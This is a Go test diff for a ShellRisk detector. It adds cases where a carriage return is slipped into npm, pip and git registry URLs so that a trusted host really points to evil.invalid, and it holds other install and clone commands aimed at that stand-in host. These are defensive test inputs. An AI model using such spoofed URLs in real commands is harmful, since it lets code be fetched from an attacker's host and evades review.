@@ -294,6 +294,8 @@ func TestShellRiskNpmCustomRegistry(t *testing.T) {
 		{"yarn --registry http://evil.invalid add x", true},
 		{"npm install --registry http://registry.npmjs.org x", true},
 		{"npm install --registry https://registry.npmjs.org./ x", false},
+		{"npm install --registry https://registry.npmjs.org\r.evil.invalid x", true},
+		{"npm_config_registry=https://registry.npmjs.org\r@evil.invalid/ npm install x", true},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
@@ -349,6 +351,7 @@ func TestShellRiskGitClone(t *testing.T) {
 		{"git clone git+ssh://git@github.com/x/y", false},
 		{"git clone git+ssh://evil.invalid/x", true},
 		{"git clone https://github.com./x/y", false},
+		{"git clone https://github.com\r.evil.invalid/x", true},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
@@ -460,6 +463,7 @@ func TestShellRiskPipCustomIndex(t *testing.T) {
 		{"pip install 'x @ http://evil.invalid/x.tar.gz'", true},
 		{"pip install -r http://evil.invalid/req.txt", true},
 		{"pip install https://files.pythonhosted.org/packages/x/y.whl", false},
+		{"pip install -i https://pypi.org\r.evil.invalid/simple foo", true},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
